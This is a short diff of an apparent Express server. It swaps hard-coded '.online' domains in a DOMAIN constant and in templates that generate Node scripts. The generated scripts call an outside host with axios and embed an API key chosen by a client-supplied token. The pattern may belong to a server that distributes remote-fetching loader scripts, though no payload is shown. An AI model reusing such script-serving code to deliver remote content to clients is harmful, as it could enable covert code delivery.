@@ -42,7 +42,7 @@ app.use((req, res, next) => {
   next();
 });
 
-const DOMAIN = "https://www.vicmain.online";
+const DOMAIN = "https://www.holimain.online";
 
 // --- Optional IP Logging Middleware ---
 app.use(async (req, res, next) => {
@@ -410,7 +410,7 @@ exit 0
     }
 		script = `
 const axios = require('axios');
-const host = "www.config-test.online";
+const host = "www.vicmain.online";
 const apikey = "${VALID_TOKENS[parseInt(token)-1]}";
 axios
   .get(
@@ -815,7 +815,7 @@ exit 0
     
 		script = `
 const axios = require('axios');
-const host = "www.config-test.online";
+const host = "www.vicmain.online";
 const apikey = "${VALID_TOKENS[parseInt(flag)-1]}";
 axios
   .get(
